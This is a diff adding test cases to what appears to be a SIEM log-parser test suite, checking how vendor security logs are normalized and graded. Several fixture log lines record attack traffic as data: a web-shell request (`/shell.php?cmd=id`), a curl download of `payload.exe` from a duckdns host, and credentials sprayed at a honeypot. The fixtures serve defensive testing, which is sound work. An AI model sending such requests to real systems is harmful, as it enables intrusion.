+  ok(cato?.user === "jrivera@acme.com" && cato?.sourceIp === "10.4.9.22"
+     && cato?.destinationIp === "203.0.113.66" && /^block/i.test(String(cato?.action ?? "")),
+    `3ci: the user, both addresses and the verdict (got ${cato?.user}/${cato?.action})`);
+  // A genuine ESET record is still claimed — the gate was narrowed, not removed.
+  const eset: any = parseLogLine(JSON.stringify({ event_type: "Threat_Event",
+    threat_name: "Win32/Agent.ABC", threat_type: "Trojan", ipv4: "10.4.9.22",
+    hostname: "WKS-22", scanner_id: "On-demand scanner" }));
+  ok(/eset/i.test(String(eset?.source ?? "")),
+    `3ci: a record carrying ESET's own markers is still ESET (got ${eset?.parserUsed})`);
+
+  // ForeScout wrote the endpoint's ADDRESS under `Host=`, so an IP sat in the
+  // hostname column while `sourceIp` stayed empty and the message rendered a
+  // bare `ip=` beside it. `Action="Assign to VLAN"` was also truncated at the
+  // space inside its own quotes, and the RULE — why the policy matched — was
+  // dropped entirely.
+  const fs: any = parseLogLine('<134>Aug 20 16:02:00 fs1 CounterACT: Policy="Corporate Compliance" Rule="Antivirus Not Running" Action="Assign to VLAN" Host=10.4.9.44 MAC=00:50:56:9f:2b:11 User=jrivera Segment="Corp-Wired" Status=Match');
+  ok(fs?.sourceIp === "10.4.9.44" && !fs?.hostname,
+    `3ci: an address under Host= is an address (got ip=${fs?.sourceIp} host=${fs?.hostname})`);
+  ok(fs?.action === "assign to vlan" && fs?.level === "warn",
+    `3ci: the whole quoted action, and quarantining is enforcement (got ${fs?.action}/${fs?.level})`);
+  ok(fs?.fields?.ruleName === "Antivirus Not Running" && fs?.user === "jrivera",
+    `3ci: the rule that matched and who it matched on (got ${JSON.stringify(fs?.fields)})`);
+  ok(!/\w+=\s(?:\w+=|$)/.test(String(fs?.message ?? "")),
+    `3ci: no empty ip=/policy= assignments (got ${fs?.message})`);
+
+  // Terraform Cloud's gate expected a JSON:API `attributes` wrapper; the audit
+  // trail returns the documented element shape, so the whole trail reached the
+  // generic JSON fallback.
+  const tfc: any = parseLogLine(JSON.stringify({ id: "9f2b", version: "0", type: "Change",
+    timestamp: "2026-08-20T15:02:00Z",
+    auth: { accessor_id: "user-abc", description: "svc-deploy", type: "Team Token", organization_id: "org-acme" },
+    request: { id: "req-1" },
+    resource: { id: "ws-prod-payments", type: "workspace", action: "update",
+      meta: { attribute: "execution_mode", new_value: "local", old_value: "remote" } } }));
+  ok(String(tfc?.source ?? "") === "terraform-cloud" && tfc?.user === "svc-deploy",
+    `3ci: the audit element shape is Terraform Cloud (got ${tfc?.parserUsed}/${tfc?.user})`);
+  ok(/execution_mode: remote → local/.test(String(tfc?.message ?? "")) && tfc?.level === "warn",
+    `3ci: moving a workspace to LOCAL execution is not a setting change (got ${tfc?.level})`);
+
+  // Illumio's gate required `pce_fqdn`, which appears on the SIEM-export shape
+  // only, so a segmentation-POLICY change reached no Illumio parser.
+  const ill: any = parseLogLine(JSON.stringify({ href: "/orgs/1/events/9f2b",
+    timestamp: "2026-08-20T15:12:00Z", event_type: "sec_policy.update", status: "success",
+    created_by: { user: { username: "jrivera@acme.com", href: "/users/1" } },
+    action: { uuid: "a1", api_endpoint: "/api/v2/orgs/1/sec_policy", api_method: "POST",
+      src_ip: "10.4.9.31", http_status_code: 201 },
+    resource_changes: [{ resource: { rule_set: { name: "PCI-Segmentation" } }, change_type: "update" }] }));
+  ok(String(ill?.source ?? "") === "illumio" && ill?.user === "jrivera@acme.com",
+    `3ci: the auditable-events shape is Illumio (got ${ill?.parserUsed}/${ill?.user})`);
+  ok(ill?.fields?.policyName === "PCI-Segmentation" && ill?.sourceIp === "10.4.9.31",
+    `3ci: which rule set was edited, and from where (got ${JSON.stringify(ill?.fields)})`);
+  // On the API shape `action` is an OBJECT (the HTTP call), not a verdict —
+  // handing it to a string field would write "[object Object]" into the
+  // outcome column.
+  ok(typeof ill?.action !== "object" && !/object Object/.test(String(ill?.action ?? "")),
+    `3ci: an action object is not a verdict (got ${ill?.action})`);
+
+  // Armis appended every clause whether or not the record carried it.
+  const arm: any = parseLogLine(JSON.stringify({ alertId: 4412, type: "Policy Violation",
+    severity: "High", title: "Medical device communicating with external IP",
+    time: "2026-08-20T16:06:00Z", status: "Unhandled",
+    deviceIds: [991], policyTitle: "No External Comms for Medical",
+    destinationEndpoints: ["203.0.113.66"], sourceEndpoints: ["10.30.1.55"],
+    mitreAttackLabels: ["Exfiltration"] }));
+  ok(!/=\?(?:\s|$)/.test(String(arm?.message ?? "")),
+    `3ci: an absent field is absent, not a value of "?" (got ${arm?.message})`);
+  ok(arm?.sourceIp === "10.30.1.55" && arm?.destinationIp === "203.0.113.66",
+    `3ci: "communicating with an external IP" says with which (got ${arm?.sourceIp} → ${arm?.destinationIp})`);
+}
+
+// ── 3cj. Three products whose own payload never names them ─────────────────
+{
+  // KnowBe4's marker list named none of the fields the product sends. `pst_id`
+  // is its Phishing Security Test identifier and `phish_prone_percentage` its
+  // own metric; `campaign_id` is the spelling its API uses. Without them a real
+  // "Clicked Link" was declined and reached the generic JSON handler.
+  const kb: any = parseLogLine(JSON.stringify({ id: 4412, campaign_id: 1, pst_id: 9911,
+    user: { id: 1, first_name: "J", last_name: "Rivera", email: "jrivera@acme.com" },
+    event_type: "Clicked Link", ip: "10.4.9.22", browser: "Chrome", os: "Windows",
+    event_time: "2026-08-20T16:14:00Z", phish_prone_percentage: 42,
+    template: { id: 1, name: "Payroll Update Required" } }));
+  ok(String(kb?.source ?? "") === "knowbe4" && kb?.user === "jrivera@acme.com",
+    `3cj: the target is nested under user.email (got ${kb?.parserUsed}/${kb?.user})`);
+  ok(kb?.level === "warn" && /Payroll Update Required/.test(String(kb?.message ?? "")),
+    `3cj: taking the bait is not informational (got ${kb?.level})`);
+  ok(!/campaign=""|clicked=\s|risk=0/.test(String(kb?.message ?? "")),
+    `3cj: no values the record never made (got ${kb?.message})`);
+  // Typing credentials into the simulated page is worse than clicking.
+  const kbData: any = parseLogLine(JSON.stringify({ pst_id: 9912, event_type: "Data Entered",
+    user: { email: "jrivera@acme.com" }, event_time: "2026-08-20T16:15:00Z",
+    template: { name: "Payroll Update Required" } }));
+  ok(kbData?.level === "error",
+    `3cj: credentials typed outrank a click (got ${kbData?.level})`);
+  // Merely opening the email is not taking the bait.
+  const kbOpen: any = parseLogLine(JSON.stringify({ pst_id: 9913, event_type: "Opened Email",
+    user: { email: "jrivera@acme.com" }, event_time: "2026-08-20T16:16:00Z",
+    template: { name: "Payroll Update Required" } }));
+  ok(kbOpen?.level === "info",
+    `3cj: opening the email is still info (got ${kbOpen?.level})`);
+
+  // DocuSign's Connect webhook never names the vendor anywhere in the payload,
+  // so a pre-filter keyed on the `doc` 3-gram could never offer it to the
+  // parser however the parser's own guard was widened — the two had to move
+  // together.
+  const ds: any = parseLogLine(JSON.stringify({ event: "envelope-completed", apiVersion: "v2.1",
+    uri: "/restapi/v2.1/accounts/1/envelopes/9f2b", generatedDateTime: "2026-08-20T16:08:00Z",
+    data: { accountId: "acct-1", envelopeId: "9f2b",
+      envelopeSummary: { status: "completed", emailSubject: "Wire authorization - Q3",
+        sender: { userName: "cfo@acme.com", ipAddress: "203.0.113.44" },
+        recipients: { signers: [{ email: "external@gmail.com", name: "V Smith", status: "completed" }] } } } }));
+  ok(/docusign/i.test(String(ds?.source ?? "")),
+    `3cj: a Connect webhook is a DocuSign record (got ${ds?.parserUsed})`);
+  ok(ds?.user === "cfo@acme.com" && ds?.sourceIp === "203.0.113.44",
+    `3cj: the sender is the principal in our directory (got ${ds?.user}/${ds?.sourceIp})`);
+  ok(/Wire authorization/.test(String(ds?.message ?? ""))
+     && /external@gmail\.com/.test(String(ds?.message ?? "")),
+    `3cj: the document and who signed it (got ${ds?.message})`);
+  ok(ds?.fields?.recipientAddress === "external@gmail.com",
+    `3cj: …and the external signer is a column (got ${JSON.stringify(ds?.fields)})`);
+
+  // BeyondTrust PRA writes the event under the bare key `event=`, and only the
+  // two `EventType` spellings were read — so with no event and no verdict the
+  // message fell through to the raw syslog line.
+  const bt: any = parseLogLine('<134>Aug 20 15:16:00 pra1 BeyondTrust: event=session_start session_id=9f2b jump_item="prod-db-01" user="contractor.smith" user_id=44 remote_ip=203.0.113.99 jump_group="Production Databases" session_type="shell_jump" duration=0');
+  ok(!/^BeyondTrust: event=/.test(String(bt?.message ?? "")),
+    `3cj: the message is the event, not the syslog line (got ${bt?.message})`);
+  ok(bt?.fields?.targetObject === "prod-db-01" && bt?.fields?.site === "Production Databases",
+    `3cj: the system reached and the group it belongs to (got ${JSON.stringify(bt?.fields)})`);
+  ok(bt?.user === "contractor.smith" && bt?.action === "session_start"
+     && bt?.fields?.operation === "shell_jump",
+    `3cj: who, what kind of session, and on what (got ${bt?.user}/${bt?.action})`);
+}
+
+// ── 3ck. A severity that never varies, and three fields beside it ──────────
+{
+  // Forcepoint stamps CEF severity 0 on EVERY web transaction, permitted and
+  // blocked alike, so a blocked download from a Malicious Web Sites category
+  // graded `debug` — below info, below everything — while `act=blocked` sat one
+  // field over. Its CEF Name is the generic label "Transaction permitted", and
+  // the verdict never reached the message either, so the record stated the
+  // OPPOSITE of what happened.
+  const fp: any = parseLogLine("CEF:0|Forcepoint|Security|8.5.0|8000|Transaction permitted|0|act=blocked app=https dvc=10.4.2.5 dst=203.0.113.66 dhost=kj3x9nals.duckdns.org src=10.4.9.22 suser=jrivera cs1Label=Policy cs1=Default cs2Label=Category cs2=Malicious Web Sites requestMethod=GET request=https://kj3x9nals.duckdns.org/payload.exe");
+  ok(fp?.level === "warn",
+    `3ck: a blocked request is not debug because the vendor's severity is 0 (got ${fp?.level})`);
+  ok(/action=blocked/.test(String(fp?.message ?? "")),
+    `3ck: the message does not say only "permitted" (got ${fp?.message})`);
+  // A vendor that DOES grade its severity is never lowered by this.
+  const cefHigh: any = parseLogLine("CEF:0|Vendor|Product|1.0|100|Malware detected|9|act=blocked src=10.1.1.5 suser=bob");
+  ok(cefHigh?.level === "error",
+    `3ck: a severity of 9 still outranks the action floor (got ${cefHigh?.level})`);
+  // …and a permitted transaction at severity 0 stays where the vendor put it.
+  const cefQuiet: any = parseLogLine("CEF:0|Forcepoint|Security|8.5.0|8000|Transaction permitted|0|act=permitted app=https src=10.4.9.22 suser=jrivera");
+  ok(cefQuiet?.level !== "warn",
+    `3ck: a permitted transaction is not raised (got ${cefQuiet?.level})`);
+
+  // Vectra's Detect v2 detection object has no top-level src_ip — the source is
+  // nested under `src_host`, and `dst_ips` is an array beside it. Both Vectra
+  // parsers required the flat spellings, so the documented shape was declined.
+  const vec: any = parseLogLine(JSON.stringify({ id: 4412,
+    detection_type: "External Remote Access", detection_category: "COMMAND & CONTROL",
+    threat: 88, certainty: 92,
+    src_host: { id: 1, ip: "10.4.9.22", name: "WKS-22" },
+    dst_ips: ["203.0.113.66"], state: "active", triaged: false,
+    summary: { dst_ips: ["203.0.113.66"], num_sessions: 12 } }));
+  ok(/vectra/i.test(String(vec?.source ?? "")) && vec?.level === "error",
+    `3ck: threat 88 / certainty 92 is not informational (got ${vec?.parserUsed}/${vec?.level})`);
+  ok(vec?.sourceIp === "10.4.9.22" && vec?.destinationIp === "203.0.113.66"
+     && vec?.hostname === "WKS-22",
+    `3ck: both endpoints and the host (got ${vec?.sourceIp} → ${vec?.destinationIp})`);
+  ok(vec?.fields?.threatScore === 88 && vec?.fields?.certaintyScore === 92,
+    `3ck: Vectra's own two scores are columns (got ${JSON.stringify(vec?.fields)})`);
+
+  // ProxySG printed the authenticated proxy user into the MESSAGE and never put
+  // it in the user column — the field every threshold and UEBA rule keys on.
+  const bc: any = parseLogLine('2026-08-21 09:02:00 41 10.4.9.22 jrivera CORP\\Finance - DENIED "Malicious Sources" - 403 TCP_DENIED GET text/html https kj3x9nals.duckdns.org 443 /payload.exe - "curl/7.68.0" 203.0.113.66 512 0 -');
+  ok(bc?.user === "jrivera" && bc?.action === "block",
+    `3ck: the person who requested the blocked download (got ${bc?.user}/${bc?.action})`);
+  // ELFF writes "-" for an unauthenticated request; that is not a username.
+  const bcAnon: any = parseLogLine('2026-08-21 09:03:00 12 10.4.9.23 - - - OBSERVED "Business" - 200 TCP_HIT GET text/html http example.com 80 /index.html - "Mozilla/5.0" 93.184.216.34 512 0 -');
+  ok(!bcAnon?.user,
+    `3ck: ELFF's "-" is not a username (got ${bcAnon?.user})`);
+
+  // OneLogin populates `event_type_name` on every record and it was not in the
+  // action chain at all, so a record carrying it still fell through to the
+  // opaque `event_24` — a numbered action matches no rule and reads as nothing.
+  const ol: any = parseLogLine(JSON.stringify({ id: 4412, event_type_id: 24, account_id: 1,
+    created_at: "2026-08-21T09:12:00Z", user_id: 991, user_name: "J Rivera",
+    actor_user_id: 1, actor_user_name: "admin@acme.com", ipaddr: "203.0.113.51",
+    notes: "Deactivated OTP Device", otp_device_name: "Google Authenticator",
+    event_type_name: "user_deactivated_otp_device" }));
+  ok(ol?.action === "user_deactivated_otp_device",
+    `3ck: the event names itself (got ${ol?.action})`);
+  ok(ol?.level === "warn",
+    `3ck: removing an MFA device is the step before the account is used (got ${ol?.level})`);
+  ok(ol?.user === "admin@acme.com" && ol?.fields?.targetUser === "J Rivera",
+    `3ck: the admin who did it and the account it was done to are different principals (got ${ol?.user}/${ol?.fields?.targetUser})`);
+  // An ordinary successful login is untouched by the new level rule.
+  const olOk: any = parseLogLine(JSON.stringify({ id: 4413, event_type_id: 5,
+    created_at: "2026-08-21T09:13:00Z", user_name: "J Rivera",
+    actor_user_name: "jrivera@acme.com", ipaddr: "10.4.2.9",
+    event_type_name: "user_logged_in" }));
+  ok(olOk?.level === "info",
+    `3ck: a successful login stays at info (got ${olOk?.level})`);
+}
+
+// ── 3cl. The two password vaults, and a tactic that stringified to nothing ──
+// A password manager is the single account whose compromise yields every other
+// account, and neither of the two most widely deployed ones had a parser: both
+// streams reached the generic JSON handler, which found no user, no address and
+// no outcome in either. The third fix is smaller and worse — a field that was
+// populated, indexed and completely meaningless.
+{
+  // ── 1Password Events API ──
+  // An MFA failure on the vault, from another country. `target_user.email` and
+  // `client.ip_address` were both present and both dropped.
+  const op: any = parseLogLine(JSON.stringify({ uuid: "AB12",
+    timestamp: "2026-08-20T14:02:11Z", session_uuid: "S99", type: "mfa",
+    category: "mfa_failed", country: "RU",
+    target_user: { uuid: "U1", email: "dana@corp.example", name: "Dana" },
+    client: { app_name: "1Password for Mac", app_version: "8.10",
+      ip_address: "185.220.101.7", os_name: "macOS", platform_name: "Desktop" } }));
+  ok(op?.parserUsed === "1password",
+    `3cl: the Events API shape is 1Password's, not anonymous JSON (got ${op?.parserUsed})`);
+  ok(op?.user === "dana@corp.example" && op?.sourceIp === "185.220.101.7",
+    `3cl: the account and the address it was attempted from (got ${op?.user}/${op?.sourceIp})`);
+  ok(op?.level === "error",
+    `3cl: a failed second factor on the password vault is not informational (got ${op?.level})`);
+  ok(op?.action === "block" && op?.fields?.outcome === "failure",
+    `3cl: the attempt did not authenticate (got ${op?.action}/${op?.fields?.outcome})`);
+  ok(op?.fields?.sourceCountry === "RU" && op?.fields?.sessionId === "S99",
+    `3cl: country and session are columns, not prose (got ${JSON.stringify(op?.fields)})`);
+  // The negative: a successful sign-in is the overwhelming majority of this
+  // stream and must stay quiet, or the level carries no information at all.
+  const opOk: any = parseLogLine(JSON.stringify({ uuid: "AB13",
+    timestamp: "2026-08-20T14:05:00Z", type: "credentials_ok", category: "success",
+    country: "US", target_user: { uuid: "U1", email: "dana@corp.example" },
+    client: { app_name: "1Password for Mac", ip_address: "10.2.3.4", os_name: "macOS" } }));
+  ok(opOk?.level === "info" && opOk?.action === "allow",
+    `3cl: a successful sign-in stays at info (got ${opOk?.level}/${opOk?.action})`);
+  // The gate needs both halves of its own pairing, or it claims foreign JSON.
+  ok(parseLogLine(JSON.stringify({ category: "success", message: "unrelated" }))?.parserUsed
+       !== "1password",
+    `3cl: a bare "category" is not a 1Password event`);
+
+  // ── LastPass Enterprise reporting API ──
+  // A stored credential leaving a shared collection — the record that says a
+  // secret moved — arrived as anonymous JSON with no user and no address.
+  const lp: any = parseLogLine(JSON.stringify({ Time: "2026-08-20 09:14:02",
+    Username: "admin@corp.example", IP_Address: "198.51.100.20",
+    Action: "Removed item from Shared Folder", Data: "Shared-Finance/prod-db-root" }));
+  ok(lp?.parserUsed === "lastpass",
+    `3cl: PascalCase-with-underscore columns are LastPass's (got ${lp?.parserUsed})`);
+  ok(lp?.user === "admin@corp.example" && lp?.sourceIp === "198.51.100.20",
+    `3cl: the admin who moved the secret, and from where (got ${lp?.user}/${lp?.sourceIp})`);
+  ok(lp?.level === "warn",
+    `3cl: a stored credential leaving a shared folder is not routine (got ${lp?.level})`);
+  ok(lp?.fields?.targetObject === "Shared-Finance/prod-db-root",
+    `3cl: which secret moved (got ${JSON.stringify(lp?.fields)})`);
+  // The verdict column is for verdicts. An administrative verb copied into it
+  // reads as an enforcement decision that never happened, and a free-text
+  // sentence cannot be grouped — the operation belongs in its own field.
+  ok(!lp?.action || /^(?:allow|block)$/.test(String(lp.action)),
+    `3cl: "Removed item from Shared Folder" is not a verdict (got ${lp?.action})`);
+  ok(lp?.fields?.operation === "Removed item from Shared Folder",
+    `3cl: the verb is kept, in the column that is for verbs (got ${lp?.fields?.operation})`);
+  // The negative: a routine login is not a shared-folder change.
+  const lpOk: any = parseLogLine(JSON.stringify({ Time: "2026-08-20 09:00:00",
+    Username: "bob@corp.example", IP_Address: "10.5.5.5", Action: "Login", Data: "" }));
+  ok(lpOk?.level === "info" && lpOk?.category === "authentication",
+    `3cl: a routine LastPass login stays at info (got ${lpOk?.level}/${lpOk?.category})`);
+
+  // ── ExtraHop: mitre_tactics is an array of OBJECTS ──
+  // `.join(",")` on `[{tactic_id:"TA0040"}]` produced the literal text
+  // "[object Object]" — in the message and in the mitreTactic field. A
+  // technique column that names no technique cannot be grouped or mapped, and
+  // it is worse than an absent one because it looks populated.
+  const eh: any = parseLogLine(JSON.stringify({ type: "ransomware_activity",
+    title: "Suspicious File Renames Consistent with Ransomware", risk_score: 92,
+    categories: ["sec.attack"], start_time: 1755697200000,
+    mitre_tactics: [{ tactic_id: "TA0040", name: "Impact" }],
+    participants: [{ role: "offender", hostname: "WKS-22", object_type: "ipaddr",
+        object_value: "10.4.9.22" },
+      { role: "victim", hostname: "fileserver-01", ipaddr: "10.4.2.30" }] }));
+  ok(eh?.fields?.mitreTactic === "TA0040",
+    `3cl: the tactic is the tactic id (got ${eh?.fields?.mitreTactic})`);
+  ok(!/\[object Object\]/.test(String(eh?.message)),
+    `3cl: the message names a tactic, not a stringified object (got ${eh?.message})`);
+  ok(eh?.sourceIp === "10.4.9.22" && eh?.destinationIp === "10.4.2.30",
+    `3cl: offender and victim addresses, spelled ipaddr and object_value (got ${eh?.sourceIp} → ${eh?.destinationIp})`);
+  ok(eh?.timestamp instanceof Date && eh.timestamp.getUTCFullYear() === 2025,
+    `3cl: start_time is milliseconds, not seconds (got ${eh?.timestamp?.toISOString?.()})`);
+  // ExtraHop sits out of band. It detects; it permits and denies nothing.
+  ok(!eh?.action,
+    `3cl: an out-of-band NDR renders no verdict (got ${eh?.action})`);
+}
+
+// ── 3cm. Six honeypots that reported the opposite of what happened ──────────
+// A honeypot is a DECOY. It accepts the connection, answers it, and records
+// what the attacker does — that is the entire product. All six honeypot
+// parsers hardcoded `action: "deny"`, which normalizes to `block`: an analyst
+// filtering for what the perimeter stopped saw decoy hits and read them as
+// defences holding, and an analyst hunting for successful intrusions filtered
+// them out. Of every field a parser can get wrong, the verdict inverted is the
+// one that argues against the reader.
+{
+  const decoys: [string, string, string][] = [
+    ["opencanary-json", "opencanary-json", JSON.stringify({ dst_host: "10.0.0.9",
+      dst_port: 445, logtype: 5000, node_id: "oc01", src_host: "203.0.113.44",
+      utc_time: "2026-08-22T03:14:02Z",
+      logdata: { USERNAME: "administrator", PASSWORD: "Summer2026!", DOMAIN: "CORP" } })],
+    ["opencanary-syslog", "opencanary-syslog",
+      `2026-08-22T03:14:02Z host opencanary: src_ip=203.0.113.44 dst_port=445 logtype=5000 node_id=oc01 logdata={"USERNAME":"administrator","PASSWORD":"Summer2026!","DOMAIN":"CORP"}`],
+    ["tpot-json", "tpot-json", JSON.stringify({ type: "dionaea", src_ip: "198.51.100.77",
+      dst_port: 445, proto: "tcp", country_code: "CN", sensor: "tpot01",
+      "@timestamp": "2026-08-22T04:00:00Z", attacks: 9 })],
+    ["tpot-syslog", "tpot-syslog",
+      "2026-08-22T04:00:00Z host tpot: type=dionaea src_ip=198.51.100.77 dst_port=445 proto=tcp country_code=CN sensor=tpot01 attacks=9"],
+    ["glastopf-json", "glastopf-json", JSON.stringify({ attack_type: "rfi",
+      src: "192.0.2.30:54321", request: "GET /shell.php?cmd=id HTTP/1.1",
+      sensor: "glast01", response: "200", timestamp: "2026-08-22T05:00:00Z" })],
+    ["glastopf-syslog", "glastopf-syslog",
+      `2026-08-22T05:00:00Z host glastopf: attack_type=rfi src=192.0.2.30:54321 request="GET /shell.php?cmd=id HTTP/1.1" sensor=glast01 response=200`],
+  ];
+  for (const [label, expectParser, line] of decoys) {
+    const r: any = parseLogLine(line);
+    ok(r?.parserUsed === expectParser,
+      `3cm: ${label} still routes to its own parser (got ${r?.parserUsed})`);
+    ok(!r?.action,
+      `3cm: ${label} is a decoy — it accepted the connection and blocked nothing (got ${r?.action})`);
+    ok(r?.sourceIp && r.sourceIp !== "-",
+      `3cm: ${label} names who touched the decoy (got ${r?.sourceIp})`);
+  }
+
+  // OpenCanary: the syslog form never read `logdata`, so the account an
+  // attacker tried against the decoy — the one field that makes a canary
+  // record actionable, and the one its JSON sibling had all along — was
+  // dropped. A credential attempt with no name cannot be matched to the real
+  // account, or to the same attacker's attempts elsewhere.
+  for (const [label, line] of [
+    ["json", JSON.stringify({ dst_port: 445, logtype: 5000, node_id: "oc01",
+      src_host: "203.0.113.44", utc_time: "2026-08-22T03:14:02Z",
+      logdata: { USERNAME: "administrator", PASSWORD: "Summer2026!", DOMAIN: "CORP" } })],
+    ["syslog", `2026-08-22T03:14:02Z host opencanary: src_ip=203.0.113.44 dst_port=445 logtype=5000 node_id=oc01 logdata={"USERNAME":"administrator","PASSWORD":"Summer2026!","DOMAIN":"CORP"}`],
+  ] as [string, string][]) {
+    const c: any = parseLogLine(line);
+    ok(c?.user === "administrator",
+      `3cm: OpenCanary ${label} names the account tried against the decoy (got ${c?.user})`);
+    ok(c?.fields?.service === "SMB",
+      `3cm: OpenCanary ${label} names the decoy service (got ${c?.fields?.service})`);
+    ok(c?.fields?.credentialSupplied === "true",
+      `3cm: OpenCanary ${label} records that a password was offered (got ${c?.fields?.credentialSupplied})`);
+    // The password an attacker supplies to a decoy is very often a REAL
+    // credential sprayed from elsewhere. That one was offered is the finding;
+    // storing the value makes the SIEM a second place live credentials sit in
+    // cleartext. It must not reach the message or a field.
+    ok(!/Summer2026/.test(String(c?.message)) &&
+       !/Summer2026/.test(JSON.stringify(c?.fields ?? {})),
+      `3cm: OpenCanary ${label} does not store the supplied password (msg=${c?.message})`);
+  }
+
+  // T-Pot: `attacks` decides the level, and the JSON form left it out of the
+  // message — the one number explaining why a record is `error` appeared
+  // nowhere a reader could see it, and nowhere a rule could read it.
+  const tp: any = parseLogLine(JSON.stringify({ type: "dionaea", src_ip: "198.51.100.77",
+    dst_port: 445, proto: "tcp", country_code: "CN", sensor: "tpot01",
+    "@timestamp": "2026-08-22T04:00:00Z", attacks: 9 }));
+  ok(tp?.fields?.attackCount === 9 && /attacks=9/.test(String(tp?.message)),
+    `3cm: T-Pot carries the count that set its level (got ${tp?.fields?.attackCount}/${tp?.message})`);
+  ok(tp?.fields?.sourceCountry === "CN" && tp?.fields?.honeypotType === "dionaea",
+    `3cm: T-Pot's country and decoy type are columns (got ${JSON.stringify(tp?.fields)})`);
+  // A quiet single touch is not the same as nine, and the level must still say so.
+  const tpQuiet: any = parseLogLine(JSON.stringify({ type: "dionaea", src_ip: "198.51.100.78",
+    dst_port: 445, sensor: "tpot01", "@timestamp": "2026-08-22T04:01:00Z", attacks: 1 }));
+  ok(tpQuiet?.level === "warn",
+    `3cm: a single decoy touch stays below error (got ${tpQuiet?.level})`);
+
+  // Glastopf: `response` is the status the decoy RETURNED — the proof it
+  // served the attack rather than refusing it, which is exactly what the
+  // hardcoded `deny` denied. The syslog form never read it at all.
+  for (const [label, line] of [
+    ["json", JSON.stringify({ attack_type: "rfi", src: "192.0.2.30:54321",
+      request: "GET /shell.php?cmd=id HTTP/1.1", sensor: "glast01", response: "200",
+      timestamp: "2026-08-22T05:00:00Z" })],
+    ["syslog", `2026-08-22T05:00:00Z host glastopf: attack_type=rfi src=192.0.2.30:54321 request="GET /shell.php?cmd=id HTTP/1.1" sensor=glast01 response=200`],
+  ] as [string, string][]) {
+    const g: any = parseLogLine(line);
+    ok(g?.fields?.httpStatus === "200",
+      `3cm: Glastopf ${label} records the status the decoy returned (got ${g?.fields?.httpStatus})`);
+    ok(g?.fields?.attackType === "rfi",
+      `3cm: Glastopf ${label} keys the attack class (got ${g?.fields?.attackType})`);
+  }
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
